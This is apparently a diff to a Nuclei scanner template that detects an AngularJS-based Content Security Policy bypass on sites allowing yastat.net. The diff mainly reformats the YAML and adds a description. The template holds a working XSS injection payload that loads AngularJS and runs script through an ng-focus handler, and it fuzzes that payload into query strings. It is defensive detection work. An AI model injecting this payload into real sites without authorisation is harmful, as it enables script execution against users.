@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,yastat-angular,vuln
 
+  description: The website's Content Security Policy (CSP) can be bypassed due to a vulnerability with Yastat Angular. This allows attackers to inject malicious code, potentially compromising user data. The IT team should review and update the CSP configuration.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "yastat.net"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "yastat.net"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: yastat_angular_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: yastat_angular_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://yastat.net/s3/milab/js/angular.min.js"></script><div ng-app><input autofocus ng-focus="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">'
+  payloads:
+    injection:
+    - '<script src="https://yastat.net/s3/milab/js/angular.min.js"></script><div ng-app><input autofocus ng-focus="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "yastat_angular_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "yastat_angular_csp_xss == true"
 # digest: 490a0046304402202c92bd535c1f747a70fa64d89aa5da84c18434e561e0ec40ea3bde96a880568002202b3bdfe1752c71ef38e78f9afccdcb04033c9493e0aeb2f5c14ad637b2dbe7fa:922c64590222798bb761d5b6d8e72950
